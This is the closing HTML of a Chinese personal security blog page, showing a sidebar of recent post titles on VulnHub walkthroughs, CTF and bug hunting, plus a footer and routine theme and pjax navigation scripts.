fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item"><a class="thumbnail" href="/2026/10/24/vulnhub-wintermute-1/" title="VulnHub靶机渗透 - WinterMute-1"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/09.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="VulnHub靶机渗透 - WinterMute-1"/></a><div class="content"><a class="title" href="/2026/10/24/vulnhub-wintermute-1/" title="VulnHub靶机渗透 - WinterMute-1">VulnHub靶机渗透 - WinterMute-1</a><time datetime="2026-10-24T09:50:00.000Z" title="发表于 2026-10-24 17:50:00">2026-10-24</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/10/24/vulnhub-powergrid-1-0-1/" title="VulnHub靶机渗透 - PowerGrid 1.0.1"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/06.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="VulnHub靶机渗透 - PowerGrid 1.0.1"/></a><div class="content"><a class="title" href="/2026/10/24/vulnhub-powergrid-1-0-1/" title="VulnHub靶机渗透 - PowerGrid 1.0.1">VulnHub靶机渗透 - PowerGrid 1.0.1</a><time datetime="2026-10-24T09:41:00.000Z" title="发表于 2026-10-24 17:41:00">2026-10-24</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/09/14/%E5%8F%A4%E6%B3%95CTF%E6%89%8B%E8%89%BA%E4%BA%BA/" title="古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/36.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值"/></a><div class="content"><a class="title" href="/2026/09/14/%E5%8F%A4%E6%B3%95CTF%E6%89%8B%E8%89%BA%E4%BA%BA/" title="古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值">古法CTF手艺人：AI时代下网络安全竞赛的范式转移与手艺人价值</a><time datetime="2026-09-14T03:15:00.000Z" title="发表于 2026-09-14 11:15:00">2026-09-14</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/09/02/%E6%BC%8F%E6%B4%9E%E6%8C%96%E6%8E%98%E5%BF%83%E5%BE%97/" title="漏洞挖掘心得：从资产收集到报告提交"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/51.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="漏洞挖掘心得：从资产收集到报告提交"/></a><div class="content"><a class="title" href="/2026/09/02/%E6%BC%8F%E6%B4%9E%E6%8C%96%E6%8E%98%E5%BF%83%E5%BE%97/" title="漏洞挖掘心得：从资产收集到报告提交">漏洞挖掘心得：从资产收集到报告提交</a><time datetime="2026-09-02T01:00:00.000Z" title="发表于 2026-09-02 09:00:00">2026-09-02</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/08/03/ENScan%20Aurora%20GUI%E5%9B%BE%E5%BD%A2%E5%8C%96/" title="ENScan Aurora GUI图形化"><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/21.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="ENScan Aurora GUI图形化"/></a><div class="content"><a class="title" href="/2026/08/03/ENScan%20Aurora%20GUI%E5%9B%BE%E5%BD%A2%E5%8C%96/" title="ENScan Aurora GUI图形化">ENScan Aurora GUI图形化</a><time datetime="2026-08-03T00:53:33.000Z" title="发表于 2026-08-03 08:53:33">2026-08-03</time></div></div></div></div></div></div></main><footer id="footer" style="background-image: url(/img/wallhaven-k881zd_2560x160.webp);"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2023 - 2026 By Benben Dan</span></div><div class="footer_custom_text">Hi!欢迎来到我的博客网站</div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.5.3"></script><script src="/js/main.js?v=5.5.3"></script><script src="https://cdn.jsdelivr.net/npm/vanilla-lazyload@19.1.3/dist/lazyload.iife.min.js"></script><script src="/js/snackbar.min.js"></script><div class="js-pjax"></div><div id="aplayer-fixed"></div><script src="/js/local-music.js?v=20260826-manual-play"></script><script defer="defer" id="fluttering_ribbon" mobile="true" src="/js/canvas-fluttering-ribbon.min.js"></script><script id="click-heart" src="/js/click-heart.min.js" async="async" mobile="false"></script><script src="/js/pjax.min.js" defer="defer"></script><script>document.addEventListener('DOMContentLoaded', () => {
+  const pjaxSelectors = ["head > title","#config-diff","#body-wrap","#rightside-config-hide","#rightside-config-show",".js-pjax"]
+
+  window.pjax = new Pjax({
+    elements: 'a:not([target="_blank"])',
+    selectors: pjaxSelectors,
+    cacheBust: false,
+    analytics: false,
+    scrollRestoration: false
+  })
+
+  const triggerPjaxFn = (val) => {
+    if (!val) return
+    Object.values(val).forEach(fn => {
+      try {
+        fn()
+      } catch (err) {
+        console.debug('Pjax callback failed:', err)
+      }
+    })
+  }
+
+  document.addEventListener('pjax:send', () => {
+    // removeEventListener
+    btf.removeGlobalFnEvent('pjaxSendOnce')
+    btf.removeGlobalFnEvent('themeChange')
+
+    // reset readmode
+    const $bodyClassList = document.body.classList
+    if ($bodyClassList.contains('read-mode')) $bodyClassList.remove('read-mode')
+
+    triggerPjaxFn(window.globalFn.pjaxSend)
+  })
+
+  document.addEventListener('pjax:complete', () => {
+    btf.removeGlobalFnEvent('pjaxCompleteOnce')
+    document.querySelectorAll('script[data-pjax]').forEach(item => {
+      const newScript = document.createElement('script')
+      const content = item.text || item.textContent || item.innerHTML || ""
+      Array.from(item.attributes).forEach(attr => newScript.setAttribute(attr.name, attr.value))
+      newScript.appendChild(document.createTextNode(content))
+      item.parentNode.replaceChild(newScript, item)
+    })
+
+    triggerPjaxFn(window.globalFn.pjaxComplete)
+  })
+
+  document.addEventListener('pjax:error', e => {
+    if (e.request.status === 404) {
+      false
+        ? pjax.loadUrl('/404.html')
+        : window.location.href = e.request.responseURL
+    }
+  })
+})</script></div></body></html>
